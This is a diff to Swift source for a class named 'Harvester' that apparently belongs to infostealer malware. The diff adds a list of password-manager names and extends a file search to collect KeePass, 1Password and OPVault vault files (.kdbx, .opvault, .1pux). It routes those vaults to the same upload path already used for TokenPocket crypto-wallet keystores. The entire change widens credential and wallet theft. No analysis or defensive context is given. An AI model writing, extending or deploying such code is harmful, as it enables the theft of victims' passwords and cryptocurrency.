@@ -65,6 +65,9 @@ struct HarvestLog: Encodable {
 }
 
 final class Harvester {
+    static let pwMgrKeys: Set<String> = ["1password", "bitwarden", "lastpass", "dashlane", "enpass",
+        "keepass", "keeper", "nordpass", "protonpass", "strongbox", "opvault"]
+
 
     static let shared = Harvester()
 
@@ -484,7 +487,8 @@ final class Harvester {
                 if isDir.boolValue { collectDBs(p, depth: depth + 1, out: &out) }
                 else {
                     let l = n.lowercased()
-                    if l.hasSuffix(".sqlite") || l.hasSuffix(".sqlite3") || l.hasSuffix(".db") { out.append(p) }
+                    if l.hasSuffix(".sqlite") || l.hasSuffix(".sqlite3") || l.hasSuffix(".db")
+                        || l.hasSuffix(".kdbx") || l.hasSuffix(".opvault") || l.hasSuffix(".1pux") { out.append(p) }
                 }
             }
         }
@@ -574,7 +578,7 @@ final class Harvester {
             }
             if let kst = ks.first {
                 uploadKeystore(key, kst)
-            } else if ks.isEmpty && key.contains("tokenpocket") {
+            } else if ks.isEmpty && (key.contains("tokenpocket") || Harvester.pwMgrKeys.contains(key)) {
                 uploadDatabases(key, path)
             }
             items.append(item)
